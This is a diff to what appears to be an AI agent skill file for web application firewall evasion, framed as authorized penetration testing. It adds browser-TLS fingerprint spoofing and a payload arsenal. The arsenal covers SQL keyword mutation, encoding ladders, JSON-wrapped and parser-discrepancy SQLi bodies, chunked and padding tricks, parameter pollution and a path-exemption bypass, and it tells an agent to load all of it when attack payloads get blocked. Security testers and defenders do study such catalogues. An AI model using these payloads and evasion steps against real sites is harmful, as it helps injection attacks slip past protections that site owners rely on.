@@ -1,7 +1,7 @@
 ---
 name: godmode-waf-bypass
-description: "Web Application Firewall evasion for authorized testing: fingerprint the WAF (wafw00f), then bypass it via encoding/normalization gaps (URL/double-URL/unicode/overlong UTF-8), case and inline-comment mutation, keyword fragmentation, chunked transfer-encoding and HTTP/2 header/body-timing desync, JSON/XML/multipart parser discrepancies (WAFFLED), JSON-wrapped SQLi (Team82), request-size padding, and origin-IP discovery to skip the WAF entirely. Includes per-WAF (Cloudflare/AWS/Akamai/Azure/F5/ModSecurity) fingerprints and tactics. Load when a payload that should work is blocked (403/406/429/challenge), when confirming a WAF sits in front of the target, or when you need to tune SQLi/XSS/RCE payloads past a filter."
-version: "1.0.0"
+description: "Web Application Firewall evasion for authorized testing: fingerprint the WAF (wafw00f), then bypass it via encoding/normalization gaps (URL/double-URL/unicode/overlong UTF-8), case and inline-comment mutation, keyword fragmentation, chunked transfer-encoding and HTTP/2 header/body-timing desync, JSON/XML/multipart parser discrepancies (WAFFLED), JSON-wrapped SQLi (Team82), request-size padding, TLS (JA3/JA4) fingerprint evasion, and origin-IP discovery to skip the WAF entirely. Includes per-WAF (Cloudflare/AWS/Akamai/Azure/F5/ModSecurity) fingerprints and tactics, and companion arsenal.md / bypasses.md. Load when a payload that should work is blocked (403/406/429/challenge), when confirming a WAF sits in front of the target, or when you need to tune SQLi/XSS/RCE payloads past a filter."
+version: "1.1.0"
 last_verified: "2026-12-25"
 category: web
 surface: "Web application behind a WAF / CDN"
@@ -74,6 +74,19 @@ sources:
     kind: docs
   - title: "PayloadsAllTheThings — WAF bypass payloads"
     url: "https://github.com/swisskyrepo/PayloadsAllTheThings"
+    kind: research
+  - title: "The Register — Cloudflare fixes ACME-validation WAF bypass reaching origin servers"
+    url: "https://www.theregister.com/2026/01/20/cloudflare_fixes_acme_validation/"
+    date: "2026-01"
+    kind: blog
+  - title: "AWS — JA3/JA4 fingerprint + header-order rules in AWS WAF"
+    url: "https://aws.amazon.com/blogs/security/"
+    kind: docs
+  - title: "Cloudflare — JA4 fingerprinting for threat detection"
+    url: "https://blog.cloudflare.com/tag/waf/"
+    kind: blog
+  - title: "HackTricks — WAF bypass"
+    url: "https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/web-vulnerabilities-methodology"
     kind: research
 ---
 
@@ -235,12 +248,81 @@ curl -s --resolve target.example:443:<origin-ip> https://target.example/   # tes
 # tools: unwaf, cloudflair-style IP hunting (authorized scope only)
 ```
 
+### TLS fingerprint (JA3/JA4) evasion
+
+Modern WAFs (AWS WAF, Cloudflare) increasingly gate on the TLS **ClientHello** fingerprint (JA3/JA4 — a hash of cipher order, extensions, ALPN, curves) and HTTP header order, not just the payload. A scripted client (`requests`, stock `curl`) has a tell-tale fingerprint that the WAF flags before it even reads your request.
+
+```bash
+# Present a browser-shaped ClientHello so JA3/JA4 matches a real browser.
+curl_chrome116 https://target.example/           # curl-impersonate (chrome/firefox builds)
+# or use a TLS-mimicking HTTP client: utls (Go), tls-client, hrequests (Python)
+```
+
+Note this is **anti-bot evasion**, not payload evasion — it gets your traffic *treated as a browser* so your payload-level bypasses aren't pre-filtered. Layered defenses (IP-rate + JA4-rate + managed bot rules) still catch spoofing; combine with legitimate-looking header order and timing.
+
+---
+
+## Payload Arsenal
+
+The technique catalogue below is the curated path; the **exhaustive cross-surface arsenal** (per-byte encodings, per-context SQLi/XSS/RCE/path-traversal mutation sets, protocol-layer tricks, and the matching sqlmap tamper chains) is in [`arsenal.md`](arsenal.md). Always confirm the mutated payload still executes at the sink.
+
+### Encoding ladder (try in order; WAF/app decode-depth mismatch is the gap)
+
+```text
+plain      '  <  >  "  ;  (  )  SELECT
+URL        %27 %3c %3e %22 %3b           double-URL %2527 -> %27 (proxy decodes twice)
+unicode    \u003c  %uff1c  ＜ (full-width)  overlong %c0%bc
+HTML ent.  &#x3c; &#60; &lt;  (HTML/attribute sinks)
+mixed/null <scr%00ipt>  %0a %0d %09 to break signature contiguity
+hex/char   0x61646d696e  CHAR(97,100)  CHR(97)||CHR(100)
+base64     where the app base64-decodes a param before using it
+```
+
+### Keyword / token mutation (defeat signature on a keyword)
+
+```sql
+UnIoN SeLeCt            -- case
+UN/**/ION SE/**/LECT    -- inline comment
+/*!50000UNION*/ SELECT  -- MySQL versioned comment
+UNIOUNIONN SELSELECTECT -- survive one-pass keyword stripping
+'OR(1)=(1)'  'OR+1=1'   -- whitespace alternatives: /**/ + %0a %0b %0c %a0 ( )
+```
+
+### Structured-body parser discrepancy (WAFFLED, 2025 — the highest-yield modern class)
+
+```json
+{"a":{"b":"' OR 1=1-- -"}}                         // nesting the WAF mis-parses
+{"q":"UNION SELECT"/*comment WAF's JSON parser chokes on*/}
+```
+```http
+Content-Disposition: form-data; name="q"
+Content-Disposition: form-data; name="q"           # duplicate — tiers read different copies
+```
+
+### JSON-wrapped SQLi (Team82, 2022 — still bypasses signature WAFs)
+
+```sql
+' OR JSON_EXTRACT('{"a":1}','$.a')=1-- -
+' OR '{"x":"y"}'::jsonb ? 'x'-- -                   -- PostgreSQL jsonb operator
+```
+
+### Protocol / size (get the bytes past inspection, not the parser)
+
+```text
+chunked TE : split the signature across tiny chunks (3\r\nq=U 4\r\nNION ...)
+HTTP/2     : header/body-timing desync; WAF decides before body (godmode-request-smuggling)
+padding    : {"junk":"A"*<tens of KB>, "q":"<payload past the inspection window>"}
+HPP        : ?q=UNI&q=ON SELECT  (ASP.NET comma-join; godmode-parameter-pollution)
+```
+
 ---
 
 ## Current Techniques & Recent CVEs
 
 | Date | Technique / research | Applies to | Notes / Source |
 |---|---|---|---|
+| 2026-01 | **Cloudflare ACME-challenge WAF bypass** — requests to `/.well-known/acme-challenge/` skipped WAF checks and reached the origin; a path-exemption gap, not a payload trick | Cloudflare edge (patched Jan 2026) | The Register / Security Affairs — exempted paths are a recurring WAF blind spot to probe |
+| 2025 | **TLS JA3/JA4 fingerprint gating + evasion** — AWS WAF (JA4 rate rules, early 2025) and Cloudflare fingerprint the ClientHello/header-order; scripted clients are flagged pre-payload, so bypass needs a browser-shaped TLS stack (curl-impersonate/utls) | AWS WAF, Cloudflare, bot-management layers | layered IP+JA4+bot rules still catch naive spoofing |
 | 2025-09 | **Parameter-pollution payload splitting** (ASP.NET comma-join) | ASP.NET behind WAFs | ~17.6% → ~70.6% bypass (Ethiack) |
 | 2025-03 | **Parser-discrepancy bypasses** (JSON/multipart/XML) | AWS, Azure, Cloud Armor, Cloudflare, ModSecurity | 1,207 confirmed; fix = RFC-strict normalization (WAFFLED) |
 | ongoing | **HTTP/2 header/body-timing desync evasion** | proxies that downgrade HTTP/2 | WAF decides before body; see `godmode-request-smuggling` |
@@ -251,7 +333,7 @@ WAF bypass is a technique class, not a CVE. Verify any product-specific bypass C
 
 ## WAF / Filter / Defense Bypass
 
-This skill *is* the bypass reference; the sections above are the technique catalogue. Layering is key: fingerprint → isolate trigger → smallest effective mutation → verify at sink. Combine encoding + fragmentation + transport for hardened WAFs, and keep `godmode-parameter-pollution` and `godmode-request-smuggling` in reach for the discrepancy-based bypasses.
+This skill *is* the bypass reference; the sections above are the technique catalogue and [`bypasses.md`](bypasses.md) is the exhaustive cross-surface playbook (every evasion axis tied to the defense it defeats and the observable it leaves, plus per-WAF tactics). Layering is key: fingerprint → isolate trigger → smallest effective mutation → verify at sink. Combine encoding + fragmentation + transport for hardened WAFs, and keep `godmode-parameter-pollution` and `godmode-request-smuggling` in reach for the discrepancy-based bypasses.
 
 ## Proving Impact (Safe PoC)
 
